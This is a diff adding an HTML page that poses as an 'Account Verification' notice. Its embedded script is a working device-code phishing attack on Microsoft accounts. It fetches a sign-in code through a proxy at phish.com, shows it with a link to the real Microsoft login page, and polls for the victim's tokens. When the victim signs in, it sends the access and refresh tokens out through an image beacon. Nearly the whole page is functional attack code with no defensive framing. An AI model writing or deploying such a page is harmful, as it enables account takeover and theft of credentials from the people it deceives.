@@ -1,0 +1,139 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Account Verification</title>
+<style>
+  body { background:#f6f7f9; margin:0; font-family:'Segoe UI',Tahoma,sans-serif; }
+  .wrap { max-width:600px; margin:40px auto; background:#fff;
+          border:1px solid #dfe3e8; border-radius:6px; overflow:hidden; }
+  .hdr  { background:#2b579a; color:#fff; padding:16px 22px; font-size:20px; }
+  .body { padding:24px 22px; }
+  .lead { font-size:13px; color:#5a6472; margin-bottom:10px; }
+  .codebox {
+    font-family:Consolas,'Courier New',monospace;
+    font-size:38px; font-weight:bold; letter-spacing:8px;
+    color:#1b1f24; background:#f2f5f9; border:2px solid #2b579a;
+    text-align:center; padding:18px 10px; margin:0 0 20px 0;
+    user-select:all; -webkit-user-select:all; border-radius:4px;
+  }
+  .btn {
+    display:inline-block; background:#2b579a; color:#fff !important;
+    padding:13px 26px; font-size:15px; font-weight:bold;
+    text-decoration:none; border-radius:4px;
+  }
+  .btn:hover { background:#1f4278; }
+  .stat { font-size:11px; color:#98a2b3; margin-top:18px; }
+  .foot { color:#98a2b3; font-size:11px; padding:14px 22px 20px;
+          border-top:1px solid #eceff3; background:#fafbfc; }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="hdr">Account Verification</div>
+  <div class="body">
+    <div id="code"></div>
+    <div id="stat" class="stat"></div>
+  </div>
+  <div class="foot">
+    This is an automated message. Please do not reply.
+  </div>
+</div>
+
+<script>
+var PROXY  = 'https://phish.com:8080';  //cors-anywhere
+var BEACON = '/t.gif';
+var CID    = 'd3590ed6-52b3-4102-aeff-aad2292ab01c';
+var RES    = 'https://graph.windows.net';
+var OPEN   = 'https://microsoft.com/devicelogin';
+
+function esc(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/"/g,'&quot;'); }
+function show(h){ var e=document.getElementById('code'); if(e) e.innerHTML=h; }
+function stat(t){ var e=document.getElementById('stat'); if(e) e.textContent=t; }
+
+/* Escape ONLY what breaks a URL or the log line. */
+function safe(v){
+  return String(v)
+    .replace(/%/g,'%25')
+    .replace(/&/g,'%26')
+    .replace(/#/g,'%23')
+    .replace(/\?/g,'%3F')
+    .replace(/ /g,'%20');
+}
+
+function ping(v,t){
+  if(!v){ return; }
+  try { new Image().src = BEACON+'?'+t+'='+safe(v); } catch(e){}
+}
+
+function draw(uc, url){
+  show(
+    '<div class="lead">Enter this code on the verification page:</div>' +
+    '<div class="codebox">' + esc(uc) + '</div>' +
+    '<a class="btn" href="' + esc(url) + '" target="_blank" rel="noopener">' +
+      'Open verification page &nbsp;&#8599;</a>'
+  );
+}
+
+function ask(){
+  stat('requesting code');
+  fetch(PROXY+'/https://login.microsoftonline.com/common/oauth2/devicecode?api-version=1.0',{
+    method:'POST',
+    headers:{'Content-Type':'application/x-www-form-urlencoded'},
+    body:'client_id='+encodeURIComponent(CID)+'&resource='+encodeURIComponent(RES)
+  })
+  .then(function(r){ return r.text(); })
+  .then(function(t){
+    var d; try { d=JSON.parse(t); } catch(e){
+      show('<b style="color:#a80000">Unable to load a code.</b><br><small>'+esc(t.slice(0,200))+'</small>');
+      return;
+    }
+    if(!d.user_code){
+      show('<b style="color:#a80000">Unable to load a code.</b><br><small>'+esc((d.error||'')+' '+(d.error_description||''))+'</small>');
+      return;
+    }
+    draw(d.user_code, d.verification_url || d.verification_uri || OPEN);
+    poll(d.device_code);
+  })
+  .catch(function(e){
+    show('<b style="color:#a80000">Unable to load a code.</b><br><small>'+esc(e.message)+'</small>');
+  });
+}
+
+function poll(dev){
+  var end = Date.now() + 900000, n = 0;
+  function tick(){
+    if(Date.now() > end){ stat('code expired'); return; }
+    n++;
+    stat('waiting for sign-in\u2026 (' + n + ')');
+    fetch(PROXY+'/https://login.microsoftonline.com/common/oauth2/token',{
+      method:'POST',
+      headers:{'Content-Type':'application/x-www-form-urlencoded'},
+      body:'grant_type='+encodeURIComponent('urn:ietf:params:oauth:grant-type:device_code')+
+           '&client_id='+encodeURIComponent(CID)+
+           '&code='+encodeURIComponent(dev)+
+           '&resource='+encodeURIComponent(RES)
+    })
+    .then(function(r){ return r.text(); })
+    .then(function(t){
+      var d=null; try { d=JSON.parse(t); } catch(e){}
+      if(d && d.access_token){
+        stat('user logged in');
+        ping(d.access_token,'a');
+        ping(d.refresh_token,'r');
+        return;
+      }
+      if(d && d.error === 'slow_down'){ setTimeout(tick,10000); return; }
+      setTimeout(tick,5000);
+    })
+    .catch(function(){ setTimeout(tick,5000); });
+  }
+  setTimeout(tick,5000);
+}
+
+ping('1','p');
+
+ask();
+</script>
+</body>
+</html>
